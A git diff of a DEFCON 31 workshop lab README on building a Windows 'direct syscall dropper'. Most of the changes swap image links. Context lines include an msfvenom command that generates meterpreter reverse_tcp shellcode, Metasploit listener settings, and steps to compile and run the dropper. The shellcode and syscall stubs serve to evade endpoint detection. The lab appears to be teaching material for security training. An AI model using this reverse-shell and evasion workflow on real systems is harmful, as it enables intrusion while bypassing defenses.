@@ -1,9 +1,9 @@
 ## LAB Exercise: Direct Syscall Dropper
 Related to the Win32 dropper, in this exercise we will make the second modification, create the direct syscall dropper and implement the required syscalls or syscall stubs from each of the four native functions directly into the assembly (dropper). We will call this the direct syscall dropper.
 <details>
-     <p align="center">
-<img width="900" alt="image" src="https://github.com/VirtualAlllocEx/DEFCON-31-Syscalls-Workshop/assets/50073731/7b2c52a9-7ca1-4c7d-a169-96f61f137b49.png">
-</p>
+
+![01](https://github.com/VirtualAlllocEx/DEFCON-31-Syscalls-Workshop/assets/50073731/a35485b3-764d-49dc-800c-d48ead185465)
+     
 </details>
 
 ## Exercise Tasks: 
@@ -154,13 +154,13 @@ extern "C" {         // This is to ensure that the names of the functions are no
 <details>
 <summary>Solution</summary>   
     <p align="center">
-<img width="500" src="https://github.com/VirtualAlllocEx/DEFCON-31-Syscalls-Workshop/assets/50073731/5fbb39c6-be30-4641-8652-6b98e478e17f.png"> 
+<img width="500" src="https://github.com/VirtualAlllocEx/DEFCON-31-Syscalls-Workshop/assets/50073731/c2db48fc-e58b-4b28-8c7c-a9d937bb1acc"> 
     </p>
     <p align="center">   
-    <img width="800" src="https://github.com/VirtualAlllocEx/DEFCON-31-Syscalls-Workshop/assets/50073731/d116e34d-8bea-4d4b-a437-a27594218a5b.png">
+    <img width="800" src="https://github.com/VirtualAlllocEx/DEFCON-31-Syscalls-Workshop/assets/50073731/ed427600-a379-405c-93bf-44d4767bce67">
     </p>
     <p align="center">
-    <img width="800" alt="image" src="https://github.com/VirtualAlllocEx/DEFCON-31-Syscalls-Workshop/assets/50073731/4b3e7f58-b6c1-492a-9516-46dcf3af942c.png">
+    <img width="800" alt="image" src="hhttps://github.com/VirtualAlllocEx/DEFCON-31-Syscalls-Workshop/assets/50073731/970270ec-71bc-4f64-9943-8d31f6c0eb03">
     </p>
 </details>     
     
@@ -242,8 +242,8 @@ First, we need to **enable support** for **Microsoft Macro Assembler (MASM)** in
 <details>
 <summary>Solution</summary> 
 <p align="center">
-<img width="1278" alt="image" src="https://user-images.githubusercontent.com/50073731/235457590-371f3519-b7cf-483d-9c1c-6bfd6368be42.png">
-<img width="590" alt="image" src="https://user-images.githubusercontent.com/50073731/235457782-780d2136-30d7-4e87-a022-687ed2557b33.png">
+<img width="1278" alt="05" src="https://github.com/VirtualAlllocEx/DEFCON-31-Syscalls-Workshop/assets/50073731/10bd7772-e52c-4edf-8a1d-1b3a220ab4ff">
+<img width="590" alt="06" src="https://github.com/VirtualAlllocEx/DEFCON-31-Syscalls-Workshop/assets/50073731/a180954c-caa3-440c-aa8f-674b52739cb9">
 </details>
 
 #### Task
@@ -251,10 +251,9 @@ We also need to set the **item type** of the **syscalls.asm** file to Microsoft 
 <details>
 <summary>Solution</summary> 
     <p align="center">
-<img width="950" alt="image" src="https://user-images.githubusercontent.com/50073731/235471947-4bcd23fc-5093-4f4d-adc8-eb3ef36f139f.png">    
-<img width="1237" alt="image" src="https://user-images.githubusercontent.com/50073731/235458968-e330799e-51ff-46bf-97ab-c7d3be7ea079.png">
-<img width="778" alt="image" src="https://user-images.githubusercontent.com/50073731/235459219-4387dc48-56f8-481c-b978-1b786843a836.png">
-    </p>
+<img width="950" alt="07" src="https://github.com/VirtualAlllocEx/DEFCON-31-Syscalls-Workshop/assets/50073731/890bf60a-0665-4382-8963-4d17dd10447d">
+<img width="1237" alt="08" src="https://github.com/VirtualAlllocEx/DEFCON-31-Syscalls-Workshop/assets/50073731/37d09a28-3240-4455-9add-60af6f455a04">
+<img width="778" alt="09" src="https://github.com/VirtualAlllocEx/DEFCON-31-Syscalls-Workshop/assets/50073731/51be1bd0-c6c4-425b-8d08-cb3cf200acd4">    </p>
 </details>     
 
     
@@ -269,13 +268,13 @@ Again, we will create our meterpreter shellcode with msfvenom in Kali Linux. To 
 msfvenom -p windows/x64/meterpreter/reverse_tcp LHOST=IPv4_Redirector_or_IPv4_Kali LPORT=80 -f c > /tmp/shellcode.txt
 ```
 <p align="center">
-<img width="800" alt="image" src="https://user-images.githubusercontent.com/50073731/235358025-7267f8c6-918e-44e9-b767-90dbd9afd8da.png">
+<img width="696" alt="10" src="https://github.com/VirtualAlllocEx/DEFCON-31-Syscalls-Workshop/assets/50073731/5b461775-5e65-42a2-8e7d-f3df33de3cd8">
 </p>
 
 The shellcode can then be copied into the direct syscall dropper poc by replacing the placeholder at the unsigned char, and the poc can be compiled as an x64 release.
      
 <p align="center">
-<img width="600" alt="image" src="https://user-images.githubusercontent.com/50073731/235414557-d236582b-5bab-4754-bd12-5f7817660c3a.png">
+<img width="479" alt="11" src="https://github.com/VirtualAlllocEx/DEFCON-31-Syscalls-Workshop/assets/50073731/b2931870-579d-4b8d-8b17-87b4f7eb370d">
 </p>
 </details>    
 
@@ -299,7 +298,7 @@ set exitonsession false
 run
 ```
 <p align="center">
-<img width="600" alt="image" src="https://user-images.githubusercontent.com/50073731/235358630-09f70617-5f6e-4f17-b366-131f8efe19d7.png">
+<img width="510" alt="12" src="https://github.com/VirtualAlllocEx/DEFCON-31-Syscalls-Workshop/assets/50073731/0e94e45f-db55-48e4-851b-5019acd54ce6">
 </p>
 </details>
  
@@ -308,7 +307,7 @@ Once the listener has been successfully started, you can run your compiled direc
 <details>
     
 <p align="center">
-<img width="800" alt="image" src="https://user-images.githubusercontent.com/50073731/235369228-84576762-b3b0-4cf7-a265-538995d42c40.png">
+<img width="674" alt="13" src="https://github.com/VirtualAlllocEx/DEFCON-31-Syscalls-Workshop/assets/50073731/121a7039-f362-46bb-b1c7-8351dfd291d4">
 </p>
 </details>
         
@@ -332,7 +331,7 @@ dumpbin /imports Path/to/Direct_Syscall_Dropper.exe
 **No imports** from the Windows APIs ``VirtualAlloc``, ``WriteProcessMemory``, ``CreateThread`` and ``WaitForSingleObject`` from kernel32.dll. This was expected and is correct.
      
 <p align="center">
-<img width="1023" alt="image" src="https://github.com/VirtualAlllocEx/DEFCON-31-Syscalls-Workshop/assets/50073731/63f2bb5d-5090-491c-8c68-f177381b2136.png">
+<img width="1023" alt="image" src="https://github.com/VirtualAlllocEx/DEFCON-31-Syscalls-Workshop/assets/50073731/08f75541-4153-4c4c-bb5b-f2c7aed4cb71">
 </p>
 </details>   
     
@@ -344,11 +343,11 @@ Then we open x64dbg and attach to the running process, note that if you open the
      
 <details>
 <p align="center">
-<img width="800" alt="image" src="https://github.com/VirtualAlllocEx/DEFCON-31-Syscalls-Workshop/assets/50073731/a8509e63-ddea-4dee-894f-b2266bb3e504.png">
+<img width="800" alt="image" src="https://github.com/VirtualAlllocEx/DEFCON-31-Syscalls-Workshop/assets/50073731/094de883-8ef6-47f2-8119-b27ae0c1e07e">
 </p>
-<p align="center">
-<img width="800" alt="image" src="https://github.com/VirtualAlllocEx/DEFCON-31-Syscalls-Workshop/assets/50073731/9b995e48-6bab-4af5-8589-d12b3ce7a3f9.png">
-</p>    
+
+![16](https://github.com/VirtualAlllocEx/DEFCON-31-Syscalls-Workshop/assets/50073731/f0ac6ada-4855-4172-b527-19988c07c41d)
+
 </details>
      
 #### Task    
@@ -358,24 +357,18 @@ Then we want to check which APIs (Win32 or Native) are being imported and from w
      
 Checking the imported symbols in our direct syscall dropper, we should again see that the Win32 APIs ``VirtualAlloc``, ``WriteProcessMemory``, ``CreateThread`` and ``WaitForSingleObject`` are no longer imported by ``kernel32.dll``, or are no longer imported in general. So the result is the same as with dumpbin and seems to be valid. 
      
-<p align="center">
-<img width="800" alt="image" src="https://github.com/VirtualAlllocEx/DEFCON-31-Syscalls-Workshop/assets/50073731/df8bde2d-f471-4176-b74f-a9d9a6ed6828.png">
-</p>    
+![17](https://github.com/VirtualAlllocEx/DEFCON-31-Syscalls-Workshop/assets/50073731/c26f3128-c0e4-4eaa-aeb4-f7e1505ee06c)
      
 Also, looking at the imported symbols (symbols register), we see that instead of asking ntdll.dll for the code of the four required native functions ``NtAllocateVirutalMemory``, ``NtWriteVirtualMemory``, ``NtCreateThreadEx`` and ``NtWaitForSingleObject``, these native functions are implemented directly in the .text region of the dropper itself. 
      
-<p align="center">
-<img width="800" alt="image" src="https://github.com/VirtualAlllocEx/DEFCON-31-Syscalls-Workshop/assets/50073731/e32b1bdd-c171-4810-ab00-db897cb9c2a6.png">
-</p>  
+![18](https://github.com/VirtualAlllocEx/DEFCON-31-Syscalls-Workshop/assets/50073731/2a22bae2-7701-4f2d-9596-317f176bc043)  
      
 We can also use the "Follow in Disassembler" function to analyse the direct syscall dropper to identify the lines of code where the calls to the native functions are made. 
      
-<p align="center">
-<img width="800" alt="image" src="https://github.com/VirtualAlllocEx/DEFCON-31-Syscalls-Workshop/assets/50073731/6de307d9-c9b4-4120-bb53-a6619c5033fb.png">
-</p>  
-<p align="center">
-<img width="800" alt="image" src="https://github.com/VirtualAlllocEx/DEFCON-31-Syscalls-Workshop/assets/50073731/b7b95a63-e0d5-4afc-93d1-b3e027360536.png">
-</p>          
+![19](https://github.com/VirtualAlllocEx/DEFCON-31-Syscalls-Workshop/assets/50073731/183d370c-bac5-4734-9712-c7f447f42ded)
+![20](https://github.com/VirtualAlllocEx/DEFCON-31-Syscalls-Workshop/assets/50073731/76436572-988f-4cc7-a775-9757f0e73a64)
+
+
 </details>
 
 #### Task
@@ -386,15 +379,10 @@ We also want to check in which module the syscall stub or the assembler instruct
      
  For example, in the context of the native function ``NtAllocateVirtualMemory``, we use the Follow in Disassembler function and should be able to see that the syscall stub is not retrieved from ntdll.dll, instead the stub is implemented directly into the .text section of the assembly. We can also see that the ``syscall`` statement and the ``return`` statement are executed from the memory location of the direct syscall dropper assembly.   
      
-<p align="center">
-<img width="800" alt="image" src="https://github.com/VirtualAlllocEx/DEFCON-31-Syscalls-Workshop/assets/50073731/c5eb2972-6760-4059-9e75-824d20e528fe.png">
-</p> 
-<p align="center">
-<img width="800" alt="image" src="https://github.com/VirtualAlllocEx/DEFCON-31-Syscalls-Workshop/assets/50073731/33471abd-4ccb-4246-98a8-a448d868cda9.png">
-</p> 
-<p align="center">
-<img width="800" alt="image" src="https://github.com/VirtualAlllocEx/DEFCON-31-Syscalls-Workshop/assets/50073731/0ce40a86-3cf8-4587-a740-12781585ea8f.png">
-</p>
+![21](https://github.com/VirtualAlllocEx/DEFCON-31-Syscalls-Workshop/assets/50073731/c566ec6c-3895-4695-8635-4f63915af264)
+![22](https://github.com/VirtualAlllocEx/DEFCON-31-Syscalls-Workshop/assets/50073731/8d843ac5-974e-4414-ae09-84454e31c1e7)
+![23](https://github.com/VirtualAlllocEx/DEFCON-31-Syscalls-Workshop/assets/50073731/4d0aa17b-5334-47f8-bd93-9782e48ab50d)
+
 </details>
 
 
